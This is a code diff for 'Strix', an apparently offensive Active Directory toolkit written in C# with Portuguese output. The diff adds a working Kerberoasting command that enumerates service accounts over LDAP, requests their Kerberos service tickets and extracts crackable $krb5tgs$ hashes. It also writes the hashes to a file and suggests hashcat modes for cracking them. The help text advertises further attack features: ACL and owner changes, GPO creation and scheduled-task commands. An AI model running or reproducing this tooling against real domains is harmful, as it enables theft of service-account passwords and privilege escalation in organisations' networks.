@@ -1,9 +1,11 @@
 using System;
+using System.IO;
+using System.Threading;
 using System.DirectoryServices;
 using System.Security.Principal;
-using System.Security.AccessControl;
-using System.Threading;
 using System.Collections.Generic;
+using System.IdentityModel.Tokens;
+using System.Security.AccessControl;
 using System.Text.RegularExpressions;
 using System.DirectoryServices.ActiveDirectory;
 using System.DirectoryServices.AccountManagement;
@@ -60,6 +62,9 @@ namespace Strix
                     break;
                 case "kerberoast":
                     FindKerberoastable();
+                    break;
+                case "roast":
+                    Kerberoast(args);
                     break;
                 case "asrep":
                     FindASREPRoastable();
@@ -134,6 +139,7 @@ namespace Strix
             Console.WriteLine("    Strix.exe foreign     (Foreign Principals em grupos)");
             Console.WriteLine("  Kerberos & Delegacoes:");
             Console.WriteLine("    Strix.exe kerberoast  (Contas alvo de Kerberoasting)");
+            Console.WriteLine("    Strix.exe roast  (Realizar tentativa de Kerberoasting)");
             Console.WriteLine("    Strix.exe asrep       (Contas com AS-REP Roasting)");
             Console.WriteLine("    Strix.exe delegations (Unconstrained, Constrained, RBCD)");
             Console.WriteLine("  Exploração de ACLs:");
@@ -143,10 +149,10 @@ namespace Strix
             Console.WriteLine("    Strix.exe setowner <dn|objeto> <Novo Owner> (Setar Novo owner para um objeto)");
             Console.WriteLine("  GPOs (Group Policies):");
             Console.WriteLine("    Strix.exe gpos          (Listar todas as GPOs)");
-            Console.WriteLine("    Strix.exe writeablegpos (GPOs com permissoes nao-padrao)");
-            Console.WriteLine("    Strix.exe gpolinks          (Onde as GPOs estão vinculadas)");
-            Console.WriteLine("    Strix.exe gplinkpermissions (Quem pode vincular GPOs)");
-            Console.WriteLine("    Strix.exe gpocreators       (Quem pode criar GPOs)");
+            Console.WriteLine("    Strix.exe writeablegpos (GPOs com permissoes nao-padrão)");
+            Console.WriteLine("    Strix.exe gpolinks          (Enumerar onde as GPOs estão vinculadas)");
+            Console.WriteLine("    Strix.exe gplinkpermissions (Enumerar quem pode vincular GPOs)");
+            Console.WriteLine("    Strix.exe gpocreators       (Enumerar quem pode criar GPOs)");
             Console.WriteLine("    Strix.exe gpocreate <NomeDaGPO> <Dominio.local> (Criar uma GPO)");
             Console.WriteLine("    Strix.exe gpocreatelink <GPO> <Dominio.local> <domain|ou|site> <NomeOuDN>");
             Console.WriteLine("    Strix.exe gposcheduletask <GPO> \"<comando>\"");
@@ -399,7 +405,6 @@ namespace Strix
                 PrintColored(String.Format("[-] Erro ao mapear trusts: {0}", ex.Message), ConsoleColor.Red);
             }
         }
-
 
         public static void FindInterestingACLs()
         {
@@ -690,6 +695,508 @@ namespace Strix
             {
                 PrintColored(String.Format("[-] Erro ao buscar alvos Kerberoast: {0}", ex.Message), ConsoleColor.Red);
             }
+        }
+
+        public static void Kerberoast(string[] args)
+                        {
+                            Dictionary<string, string> arguments = new Dictionary<string, string>(StringComparer.OrdinalIgnoreCase);
+                            int startIdx = (args != null && args.Length > 0 && args[0].Equals("kerberoast", StringComparison.OrdinalIgnoreCase)) ? 1 : 0;
+                            if (args != null)
+                            {
+                                for (int i = startIdx; i < args.Length; i++)
+                                {
+                                    string arg = args[i];
+                                    if (string.IsNullOrEmpty(arg) || !arg.StartsWith("/")) continue;
+                                    int sep = arg.IndexOf(':');
+                                    if (sep == -1) arguments[arg.ToLower()] = "True";
+                                    else arguments[arg.Substring(0, sep).ToLower()] = arg.Substring(sep + 1).Trim('"');
+                                }
+                            }
+
+                            string user = arguments.ContainsKey("/user") ? arguments["/user"] : "";
+                            bool all = arguments.ContainsKey("/all");
+                            List<string> users = null;
+
+                    if (arguments.ContainsKey("/users"))
+                    {
+                        users = new List<string>();
+                        string raw = arguments["/users"];
+                        if (File.Exists(raw))
+                        {
+                            foreach (string line in File.ReadAllLines(raw))
+                                if (!string.IsNullOrEmpty(line.Trim())) users.Add(line.Trim());
+                        }
+                        else
+                        {
+                            foreach (string u in raw.Split(','))
+                                if (!string.IsNullOrEmpty(u.Trim())) users.Add(u.Trim());
+                        }
+                    }
+
+                    else if (!string.IsNullOrEmpty(user))
+                    {
+                        users = new List<string>();
+                        users.Add(user);
+                    }
+
+                    if (arguments.ContainsKey("/help") || arguments.Count == 0)
+                    {
+                        ShowRoastHelp();
+                        return;
+                    }
+                    if (arguments.ContainsKey("/users") && users.Count == 0)
+                    {
+                        Console.WriteLine("[X] Nenhum usuario informado em /users.");
+                        return;
+                    }
+
+                    int selectionCount = (all ? 1 : 0) +
+                                         (arguments.ContainsKey("/user") ? 1 : 0) +
+                                         (arguments.ContainsKey("/users") ? 1 : 0);
+
+                    if (selectionCount != 1)
+                    {
+                        Console.WriteLine("[X] Especifique um alvo: /all, /user ou /users.");
+                        Console.WriteLine("[*] Utilize /help para consultar os parametros.");
+                        return;
+                    }
+
+                    string ou = arguments.ContainsKey("/ou") ? arguments["/ou"] : "";
+                    string domain = arguments.ContainsKey("/domain") ? arguments["/domain"] : "";
+                    string dc = arguments.ContainsKey("/dc") ? arguments["/dc"] : "";
+                    string ldapFilter = arguments.ContainsKey("/ldapfilter") ? arguments["/ldapfilter"].Trim('"').Trim('\'') : "";
+                    string outFile = arguments.ContainsKey("/outfile") ? arguments["/outfile"] : "";
+                    bool simpleOutput = arguments.ContainsKey("/simple");
+                    bool listOnly = arguments.ContainsKey("/stats");
+                    bool ldaps = arguments.ContainsKey("/ldaps");
+                    int resultLimit = arguments.ContainsKey("/resultlimit") ? Convert.ToInt32(arguments["/resultlimit"]) : 0;
+                    int delay = 0;
+                    System.Net.NetworkCredential cred = null;
+
+                    if (arguments.ContainsKey("/delay"))
+                    {
+                        if (arguments["/delay"] == "True" ||
+                            !Int32.TryParse(arguments["/delay"], out delay) || delay < 0)
+                        {
+                            Console.WriteLine("[X] Informe um valor valido para /delay. Exemplo: /delay:1000");
+                            return;
+                        }
+                    
+                        if (delay > 0 && delay < 100)
+                        {
+                            Console.WriteLine("[!] AVISO: /delay e em milissegundos. Use um valor >= 100.");
+                            return;
+                        }
+                    }
+
+                    if (arguments.ContainsKey("/creduser"))
+                    {
+                        if (arguments["/creduser"].IndexOf('\\') == -1)
+                        {
+                            Console.WriteLine("\r\n[X] /creduser deve estar no formato dominio\\usuario\r\n");
+                            return;
+                        }
+                        if (!arguments.ContainsKey("/credpassword"))
+                        {
+                            Console.WriteLine("\r\n[X] /credpassword e obrigatorio quando /creduser e usado\r\n");
+                            return;
+                        }
+                        string[] parts = arguments["/creduser"].Split('\\');
+                        cred = new System.Net.NetworkCredential(parts[1], arguments["/credpassword"], parts[0]);
+                    }
+
+                    if (string.IsNullOrEmpty(domain))
+                    {
+                        try
+                        {
+                            domain = System.DirectoryServices.ActiveDirectory.Domain.GetCurrentDomain().Name;
+                        }
+                        catch (Exception ex)
+                        {
+                            Console.WriteLine("[X] Nao foi possivel detectar o dominio atual: " + ex.Message);
+                            Console.WriteLine("[X] Especifique manualmente com /domain:<dominio>");
+                            return;
+                        }
+                    }
+
+                    Console.WriteLine("[*] Dominio alvo         : " + domain);
+                    if (!string.IsNullOrEmpty(dc)) Console.WriteLine("[*] DC                   : " + dc);
+                    if (users != null) Console.WriteLine("[*] Usuarios alvo        : " + string.Join(", ", users.ToArray()));
+                    if (!string.IsNullOrEmpty(ou)) Console.WriteLine("[*] OU                   : " + ou);
+                    Console.WriteLine();
+
+
+                    Func<string, string> escapeLdap = delegate(string input)
+                    {
+                        return input.Replace("\\", "\\5c").Replace("*", "\\2a").Replace("(", "\\28").Replace(")", "\\29").Replace("\0", "\\00");
+                    };
+
+                    Func<SearchResult, string, string> getProp = delegate(SearchResult r, string name)
+                    {
+                        if (r.Properties.Contains(name) && r.Properties[name].Count > 0) return r.Properties[name][0].ToString();
+                        return "";
+                    };
+
+                    Func<SearchResult, string, int> getPropInt = delegate(SearchResult r, string name)
+                    {
+                        if (r.Properties.Contains(name) && r.Properties[name].Count > 0) return Convert.ToInt32(r.Properties[name][0]);
+                        return 0;
+                    };
+
+                    Func<SearchResult, string, long> getPropLong = delegate(SearchResult r, string name)
+                    {
+                        if (r.Properties.Contains(name) && r.Properties[name].Count > 0)
+                        {
+                            object val = r.Properties[name][0];
+                            if (val is long) return (long)val;
+                            return Convert.ToInt64(val);
+                        }
+                        return 0;
+                    };
+
+
+                    Func<byte[], int[], Dictionary<string, object>> asn1Read = null;
+                    asn1Read = delegate(byte[] buffer, int[] offsetRef)
+                    {
+                        int offset = offsetRef[0];
+                        byte tag = buffer[offset++];
+                        bool constructed = (tag & 0x20) != 0;
+
+                        int length = buffer[offset++];
+                        if ((length & 0x80) != 0)
+                        {
+                            int numBytes = length & 0x7F;
+                            length = 0;
+                            for (int i = 0; i < numBytes; i++) length = (length << 8) | buffer[offset++];
+                        }
+
+                        byte[] content = new byte[length];
+                        Array.Copy(buffer, offset, content, 0, length);
+
+                        List<Dictionary<string, object>> children = new List<Dictionary<string, object>>();
+                        if (constructed)
+                        {
+                            int childEnd = offset + length;
+                            int[] childOffsetRef = new int[] { offset };
+                            while (childOffsetRef[0] < childEnd) children.Add(asn1Read(buffer, childOffsetRef));
+                        }
+
+                        offset += length;
+                        offsetRef[0] = offset;
+
+                        Dictionary<string, object> node = new Dictionary<string, object>();
+                        node["found"] = true;
+                        node["tag"] = tag;
+                        node["constructed"] = constructed;
+                        node["content"] = content;
+                        node["children"] = children;
+                        return node;
+                    };
+
+                    Func<byte[], int[], int> asn1ChildCount = delegate(byte[] buffer, int[] offsetRef)
+                    {
+                        Dictionary<string, object> n = asn1Read(buffer, offsetRef);
+                        return ((List<Dictionary<string, object>>)n["children"]).Count;
+                    };
+
+                    Func<Dictionary<string, object>, int, Dictionary<string, object>> asn1GetContext = delegate(Dictionary<string, object> node, int tagNumber)
+                    {
+                        List<Dictionary<string, object>> children = (List<Dictionary<string, object>>)node["children"];
+                        foreach (Dictionary<string, object> child in children)
+                        {
+                            bool constructed = (bool)child["constructed"];
+                            byte tag = (byte)child["tag"];
+                            if (constructed && (tag & 0xC0) == 0x80 && (tag & 0x1F) == tagNumber)
+                                return child;
+                        }
+                        Dictionary<string, object> notFound = new Dictionary<string, object>();
+                        notFound["found"] = false;
+                        notFound["children"] = new List<Dictionary<string, object>>();
+                        return notFound;
+                    };
+
+                    const int AES_FLAGS = 0x10 | 0x20;
+                    const int UAC_DONT_REQUIRE_PREAUTH = 0x400000;
+
+                    List<Dictionary<string, object>> accounts = new List<Dictionary<string, object>>();
+
+                    try
+                    {
+
+                        string protocolAndHost = "LDAP://";
+                        
+                        if (!string.IsNullOrEmpty(dc))
+                        {
+                            protocolAndHost += dc;
+                            if (ldaps)
+                                protocolAndHost += ":636";
+                            protocolAndHost += "/";
+                        }
+                        else if (ldaps)
+                        {
+                            Console.WriteLine("[X] LDAPS requer um controlador de dominio (/dc).");
+                            return;
+                        }
+
+                        string dn;
+                        
+                        if (!string.IsNullOrEmpty(ou))
+                        {
+                            dn = ou;
+                        }
+                        else
+                        {
+                            string[] domainParts = domain.Split('.');
+                            List<string> dcParts = new List<string>();
+                            foreach (string p in domainParts) dcParts.Add("DC=" + p);
+                            dn = string.Join(",", dcParts.ToArray());
+                        }
+
+                        string path = protocolAndHost + dn;
+
+                        DirectoryEntry entry = (cred == null)
+                            ? new DirectoryEntry(path)
+                            : new DirectoryEntry(path, cred.Domain + "\\" + cred.UserName, cred.Password);
+
+                        DirectorySearcher searcher = new DirectorySearcher(entry);
+
+                        string filter = "(&(objectCategory=user)(servicePrincipalName=*)(!(objectClass=computer))(!(userAccountControl:1.2.840.113556.1.4.803:=2)))";
+
+                        if (users != null && users.Count == 1)
+                        {
+                            filter = "(&" + filter + "(sAMAccountName=" + escapeLdap(users[0]) + "))";
+                        }
+                        else if (users != null && users.Count > 1)
+                        {
+                            string orClause = "";
+                            foreach (string u in users) orClause += "(sAMAccountName=" + escapeLdap(u) + ")";
+                            filter = "(&" + filter + "(|" + orClause + "))";
+                        }
+
+                        if (!string.IsNullOrEmpty(ldapFilter))
+                            filter = "(&" + filter + ldapFilter + ")";
+
+                        searcher.Filter = filter;
+                        searcher.PropertiesToLoad.Add("samaccountname");
+                        searcher.PropertiesToLoad.Add("serviceprincipalname");
+                        searcher.PropertiesToLoad.Add("msds-supportedencryptiontypes");
+                        searcher.PropertiesToLoad.Add("useraccountcontrol");
+                        searcher.PropertiesToLoad.Add("pwdlastset");
+
+                        if (resultLimit > 0) searcher.SizeLimit = resultLimit;
+
+                        SearchResultCollection results = searcher.FindAll();
+
+                        foreach (SearchResult result in results)
+                        {
+                            Dictionary<string, object> acc = new Dictionary<string, object>();
+
+                            acc["sam"] = getProp(result, "samaccountname");
+
+                            List<string> spns = new List<string>();
+                            if (result.Properties.Contains("serviceprincipalname"))
+                                foreach (object v in result.Properties["serviceprincipalname"])
+                                    spns.Add(v.ToString());
+                            acc["spns"] = spns;
+
+                            int encTypes = getPropInt(result, "msds-supportedencryptiontypes");
+                            acc["aes"] = (encTypes & AES_FLAGS) != 0;
+
+                            int uac = getPropInt(result, "useraccountcontrol");
+                            acc["preauth"] = (uac & UAC_DONT_REQUIRE_PREAUTH) == 0;
+
+                            long pwdLastSet = getPropLong(result, "pwdlastset");
+                            acc["pwdset"] = pwdLastSet > 0 ? (object)DateTime.FromFileTime(pwdLastSet) : null;
+
+                            accounts.Add(acc);
+                        }
+
+                        results.Dispose();
+                        searcher.Dispose();
+                        entry.Dispose();
+                    }
+                    catch (Exception ex)
+                    {
+                        Console.WriteLine("[X] Erro ao consultar LDAP: " + ex.Message);
+                        return;
+                    }
+
+                    if (accounts.Count == 0)
+                    {
+                        Console.WriteLine("[!] Nenhuma conta kerberoastable encontrada com os criterios informados.");
+                        return;
+                    }
+
+                    Console.WriteLine("[*] " + accounts.Count + " conta(s) kerberoastable encontrada(s):\r\n");
+
+                    foreach (Dictionary<string, object> acc in accounts)
+                    {
+                        List<string> spns = (List<string>)acc["spns"];
+                        Console.WriteLine("    - " + acc["sam"]);
+                        Console.WriteLine("        SPN(s)           : " + string.Join(", ", spns.ToArray()));
+                        Console.WriteLine("        Suporta AES      : " + ((bool)acc["aes"] ? "Sim" : "NAO (RC4 - fraco)"));
+                        Console.WriteLine("        Requer pre-auth  : " + ((bool)acc["preauth"] ? "Sim" : "NAO (AS-REP roastable tambem!)"));
+                        if (acc["pwdset"] != null)
+                            Console.WriteLine("        Senha definida em: " + ((DateTime)acc["pwdset"]).ToString("yyyy-MM-dd"));
+                        Console.WriteLine();
+                    }
+
+                    if (listOnly)
+                    {
+                        Console.WriteLine("[*] /stats informado - nenhum TGS foi solicitado.");
+                        return;
+                    }
+
+                    List<string> outputLines = new List<string>();
+
+                    foreach (Dictionary<string, object> acc in accounts)
+                    {
+                        List<string> spns = (List<string>)acc["spns"];
+                        if (spns.Count == 0) continue;
+
+                        string sam = (string)acc["sam"];
+                        string spn = spns[0];
+                        string realm = domain.ToUpper();
+
+                        Console.WriteLine("[*] Solicitando TGS para '" + sam + "' usando SPN '" + spn + "'...");
+
+                        byte[] apReq;
+                        try
+                        {
+                            KerberosRequestorSecurityToken kerbToken = new KerberosRequestorSecurityToken(spn);
+                            apReq = kerbToken.GetRequest();
+                        }
+                        catch (Exception ex)
+                        {
+                            Console.WriteLine("    [X] Falha: " + ex.Message + "\r\n");
+                            continue;
+                        }
+
+                        if (apReq == null || apReq.Length == 0)
+                        {
+                            Console.WriteLine("    [X] Falha: GetRequest() retornou vazio (sem permissao ou SPN invalido).\r\n");
+                            continue;
+                        }
+
+                        int krbApReqOffset = -1;
+                        for (int i = 0; i < apReq.Length - 1; i++)
+                        {
+                            if (apReq[i] != 0x6E) continue;
+                            try
+                            {
+                                int[] probeRef = new int[] { i };
+                                if (asn1ChildCount(apReq, probeRef) > 0) { krbApReqOffset = i; break; }
+                            }
+                            catch { }
+                        }
+
+                        if (krbApReqOffset == -1)
+                        {
+                            Console.WriteLine("    [X] Falha ao localizar AP-REQ no blob retornado.\r\n");
+                            continue;
+                        }
+
+                        int[] offsetRef = new int[] { krbApReqOffset };
+                        Dictionary<string, object> apReqTlv = asn1Read(apReq, offsetRef);
+                        Dictionary<string, object> apReqSeq = ((List<Dictionary<string, object>>)apReqTlv["children"])[0];
+                        Dictionary<string, object> ticketCtx = asn1GetContext(apReqSeq, 3);
+                        Dictionary<string, object> ticketApp = ((List<Dictionary<string, object>>)ticketCtx["children"])[0];
+                        Dictionary<string, object> ticketSeq = ((List<Dictionary<string, object>>)ticketApp["children"])[0];
+                        Dictionary<string, object> encPartCtx = asn1GetContext(ticketSeq, 3);
+                        Dictionary<string, object> encryptedDataSeq = ((List<Dictionary<string, object>>)encPartCtx["children"])[0];
+                        Dictionary<string, object> etypeCtx = asn1GetContext(encryptedDataSeq, 0);
+                        Dictionary<string, object> cipherCtx = asn1GetContext(encryptedDataSeq, 2);
+
+                        if (!(bool)etypeCtx["found"] || !(bool)cipherCtx["found"])
+                        {
+                            Console.WriteLine("    [X] Falha ao parsear AP-REQ/Ticket (estrutura ASN.1 inesperada).\r\n");
+                            continue;
+                        }
+
+                        Dictionary<string, object> etypeNode = ((List<Dictionary<string, object>>)etypeCtx["children"])[0];
+                        Dictionary<string, object> cipherNode = ((List<Dictionary<string, object>>)cipherCtx["children"])[0];
+
+                        int etype = 0;
+                        foreach (byte b in (byte[])etypeNode["content"]) etype = (etype << 8) | b;
+                        byte[] cipherText = (byte[])cipherNode["content"];
+
+                        string etypeName =
+                            etype == 23 ? "RC4-HMAC (fraco - recomendado migrar para AES)" :
+                            etype == 17 ? "AES128-CTS-HMAC-SHA1-96" :
+                            etype == 18 ? "AES256-CTS-HMAC-SHA1-96" :
+                            "etype desconhecido (" + etype + ")";
+
+                        Console.WriteLine("    [+] EType: " + etypeName);
+
+                        string hash = null;
+
+                        if (etype == 23 && cipherText.Length >= 16)
+                        {
+                            byte[] checksum = new byte[16];
+                            Array.Copy(cipherText, 0, checksum, 0, 16);
+                            byte[] edata2 = new byte[cipherText.Length - 16];
+                            Array.Copy(cipherText, 16, edata2, 0, edata2.Length);
+
+                            hash = "$krb5tgs$23$*" + sam + "$" + realm + "$" + spn + "*$" +
+                                   BitConverter.ToString(checksum).Replace("-", "").ToLower() + "$" +
+                                   BitConverter.ToString(edata2).Replace("-", "").ToLower();
+                        }
+                        else if ((etype == 17 || etype == 18) && cipherText.Length >= 12)
+                        {
+                            int edata2Len = cipherText.Length - 12;
+                            byte[] checksum = new byte[12];
+                            byte[] edata2 = new byte[edata2Len];
+                            Array.Copy(cipherText, edata2Len, checksum, 0, 12);
+                            Array.Copy(cipherText, 0, edata2, 0, edata2Len);
+                            hash = "$krb5tgs$" + etype + "$*" + sam + "$" + realm + "$" + spn + "*$" +
+                                   BitConverter.ToString(checksum).Replace("-", "").ToLower() + "$" +
+                                   BitConverter.ToString(edata2).Replace("-", "").ToLower();
+                        }
+                        else
+                        {
+                            Console.WriteLine("    [X] Nao foi possivel formatar o hash (etype nao suportado ou ciphertext curto).\r\n");
+                            continue;
+                        }
+
+                        string line = simpleOutput ? (sam + ":" + hash) : hash;
+                        outputLines.Add(line);
+
+                        if (string.IsNullOrEmpty(outFile))
+                        {
+                            Console.WriteLine();
+                            Console.WriteLine(line);
+                            Console.WriteLine();
+                        }
+
+                        if (delay > 0) Thread.Sleep(delay);
+                    }
+
+                    if (!string.IsNullOrEmpty(outFile))
+                    {
+                        File.WriteAllLines(outFile, outputLines.ToArray());
+                        Console.WriteLine("\r\n[*] " + outputLines.Count + " hash(es) gravado(s) em: " + outFile);
+                        Console.WriteLine("[*] Use: hashcat -m 13100 (RC4) / -m 19600 (AES128) / -m 19700 (AES256)");
+                    }
+                }
+
+        private static void ShowRoastHelp()
+        {
+            Console.WriteLine("    Strix.exe roast");
+            Console.WriteLine();
+            Console.WriteLine("  Parameters:");
+            Console.WriteLine("    /help                 Menu de ajuda");
+            Console.WriteLine("    /all                  Enumerar todas as contas com SPN");
+            Console.WriteLine("    /user:<username>      Especificar apenas um arquivo");
+            Console.WriteLine("    /users:<list/file>    Especificar múltiplos usuários ou um arquivo");
+            Console.WriteLine("    /domain:<domain>      Especificar o domínio");
+            Console.WriteLine("    /dc:<hostname>        Especificar um Domain Controler");
+            Console.WriteLine("    /ou:<DN>              Especificar um DN base de pesquisa");
+            Console.WriteLine("    /stats                Modo de reconhecimento.");
+            Console.WriteLine("    /simple               Exibir apenas o hash");
+            Console.WriteLine("    /outfile:<path>       Salvar hashes em um arquivo");
+            Console.WriteLine("    /delay:<ms>           Delay entre as requisições para cada conta");
+            Console.WriteLine("    /ldaps                Utilizar LDAPS");
+            Console.WriteLine();
         }
 
         public static void FindASREPRoastable()
